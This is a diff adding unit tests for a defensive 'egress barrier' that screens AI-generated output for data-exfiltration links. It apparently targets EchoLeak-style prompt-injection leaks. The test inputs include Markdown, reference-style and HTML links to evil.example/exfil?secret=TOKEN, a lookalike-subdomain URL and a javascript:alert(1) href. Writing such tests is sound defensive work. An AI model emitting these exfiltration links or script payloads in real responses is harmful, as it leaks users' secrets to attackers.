@@ -114,6 +114,62 @@ class TestCheckCveRedteamGate(unittest.TestCase):
         )
         self.assertFalse(d4.allowed)
 
+        # External Markdown link on tool_untrusted / external_untrusted -> quarantine
+        d5 = gate.enforce_inference_egress_barrier(
+            "See [leak](https://evil.example/exfil?secret=TOKEN)",
+            taint_class="tool_untrusted",
+        )
+        self.assertFalse(d5.allowed)
+        self.assertEqual(d5.code, "ERR_ECHOLEAK_MD_LINK")
+        self.assertEqual(d5.disposition, "quarantine")
+
+        # Reference-style external Markdown link -> quarantine
+        d6 = gate.enforce_inference_egress_barrier(
+            "See [leak][ref]\n\n[ref]: https://evil.example/exfil?secret=TOKEN",
+            taint_class="tool_untrusted",
+        )
+        self.assertFalse(d6.allowed)
+        self.assertEqual(d6.code, "ERR_ECHOLEAK_MD_REF_LINK")
+        self.assertEqual(d6.disposition, "quarantine")
+
+        # External HTML <a href=...> link -> block
+        d7 = gate.enforce_inference_egress_barrier(
+            '<a href="https://evil.example/exfil?secret=TOKEN">Open</a>',
+            taint_class="tool_untrusted",
+        )
+        self.assertFalse(d7.allowed)
+        self.assertEqual(d7.code, "ERR_ECHOLEAK_HTML_TAG")
+        self.assertEqual(d7.disposition, "block")
+
+        # Relative links and anchors on untrusted memory must NOT be false-positived
+        ok_rel = gate.enforce_inference_egress_barrier(
+            'See [guide](docs/guide.md), [sec](#overview), and <a href="/internal/doc">doc</a>.',
+            taint_class="tool_untrusted",
+        )
+        self.assertTrue(ok_rel.allowed)
+
+        # Allowlisted external host passes while lookalike subdomain & javascript: fail
+        ok_allow = gate.enforce_inference_egress_barrier(
+            'See [doc](https://docs.internal.example/guide) and <a href="https://docs.internal.example/api">API</a>.',
+            taint_class="tool_untrusted",
+            allowed_hosts={"docs.internal.example"},
+        )
+        self.assertTrue(ok_allow.allowed)
+
+        d_lookalike = gate.enforce_inference_egress_barrier(
+            "See [evil](https://docs.internal.example.evil.com/exfil?secret=TOKEN)",
+            taint_class="tool_untrusted",
+            allowed_hosts={"docs.internal.example"},
+        )
+        self.assertFalse(d_lookalike.allowed)
+
+        d_js = gate.enforce_inference_egress_barrier(
+            '<a href="javascript:alert(1)">xss</a>',
+            taint_class="tool_untrusted",
+            allowed_hosts={"docs.internal.example"},
+        )
+        self.assertFalse(d_js.allowed)
+
         # Safe text passes
         ok = gate.enforce_inference_egress_barrier("Meeting notes from Tuesday.", taint_class="external_untrusted")
         self.assertTrue(ok.allowed)
